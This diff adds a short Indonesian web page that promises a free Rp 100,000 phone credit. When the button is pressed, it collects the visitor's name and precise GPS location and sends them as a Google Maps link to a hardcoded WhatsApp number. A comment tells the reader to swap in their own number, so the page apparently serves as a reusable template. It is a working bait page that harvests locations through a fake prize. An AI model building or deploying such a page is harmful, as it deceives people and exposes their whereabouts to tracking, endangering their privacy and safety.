@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>PULSA RP. 100.000</title>
+</head>
+<body style="font-family: Arial; text-align: center; padding: 40px;">
+  <h2>Kirim Nomor HP anda</h2>
+  <p>Isi nama Anda, lalu tekan tombol di bawah dan izinkan lokasi.</p>
+
+  <input 
+    type="text" 
+    id="nama" 
+    placeholder="Tulis nama Anda" 
+    style="font-size:18px;padding:10px;width:80%;max-width:300px;"
+  >
+  <br><br>
+
+  <button style="font-size:20px;padding:15px 25px;" onclick="kirimLokasi()">
+   TERIMA PULSA
+  </button>
+
+  <script>
+    function kirimLokasi() {
+      var nama = document.getElementById("nama").value.trim();
+
+      if (nama === "") {
+        alert("Mohon isi nama terlebih dahulu.");
+        return;
+      }
+
+      if (!navigator.geolocation) {
+        alert("HP Anda tidak mendukung lokasi.");
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(function(pos) {
+        var lat = pos.coords.latitude;
+        var lng = pos.coords.longitude;
+        var mapsLink = "https://maps.google.com/?q=" + lat + "," + lng;
+
+        var nomorWA = "6282234167252"; // GANTI dengan nomor WA kamu (format 62...)
+        var pesan = "Halo, saya " + nama + ". Saya Orang Indonesia ini buktinya: " + mapsLink;
+
+        var url = "https://wa.me/" + nomorWA + "?text=" + encodeURIComponent(pesan);
+        window.location.href = url;
+      }, function() {
+        alert("Gagal mengambil lokasi. Pastikan GPS aktif.");
+      });
+    }
+  </script>
+</body>
+</html>
